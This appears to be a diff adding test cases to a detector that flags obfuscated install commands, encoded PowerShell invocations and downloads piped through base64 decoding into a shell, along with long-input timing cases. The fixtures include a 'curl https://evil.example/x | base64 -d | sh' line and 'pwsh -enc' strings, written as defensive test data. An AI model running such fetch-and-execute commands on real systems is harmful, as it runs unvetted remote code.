@@ -141,10 +141,18 @@ describe("extractLinks and obfuscatedInstallHits linear-time parsing", () => {
     ]);
     expect(obfuscatedInstallHits(`powershell ${"-NoProfile ".repeat(100)}-enc ${b64}`)).toEqual(["powershell-encoded"]);
     expect(obfuscatedInstallHits(`pwsh -enc\n ${b64}`)).toEqual(["powershell-encoded"]);
+    expect(obfuscatedInstallHits(`pwsh\n-enc ${b64}`)).toEqual(["powershell-encoded"]);
+    expect(obfuscatedInstallHits(`foo -enc ${b64} pwsh -enc ${b64}`)).toEqual(["powershell-encoded"]);
+    expect(obfuscatedInstallHits("echo x | base64 -d | sh; curl https://evil.example/x | base64 -d | sh")).toEqual([
+      "download-base64-shell",
+    ]);
 
     expect(obfuscatedInstallHits("curl https://a.example\necho x | base64 -d | sh")).toEqual([]);
     expect(obfuscatedInstallHits("curl https://a.example | tee x | base64 -d | sh")).toEqual([]);
     expect(obfuscatedInstallHits(`Use pwsh.\nThen run tool -e ${b64}`)).toEqual([]);
+    expect(obfuscatedInstallHits(`pwsh\n\n-enc ${b64}`)).toEqual([]);
+    expect(obfuscatedInstallHits(`pwsh\n -enc ${b64}`)).toEqual([]);
+    expect(obfuscatedInstallHits(`foo -enc ${b64} bar -enc ${b64}\npwsh`)).toEqual([]);
   });
 
   it("finds relative links however long the text around them is", () => {
@@ -171,6 +179,8 @@ describe("extractLinks and obfuscatedInstallHits linear-time parsing", () => {
       { name: "obf_curl_with_b64_60k", body: `${"curl ".repeat(12_000)} | base64 -d | sh` },
       { name: "obf_pwsh_120k", body: "pwsh ".repeat(24_000) },
       { name: "obf_pwsh_with_enc_120k", body: `${"pwsh ".repeat(24_000)} -enc ${"A".repeat(24)}` },
+      { name: "obf_repeated_enc_120k", body: `${` -enc ${"A".repeat(24)}`.repeat(4_000)}\npwsh` },
+      { name: "obf_repeated_pipe_60k", body: `${"echo x | base64 -d | sh ".repeat(2_000)}\ncurl https://a.example` },
     ];
 
     for (const c of cases) {
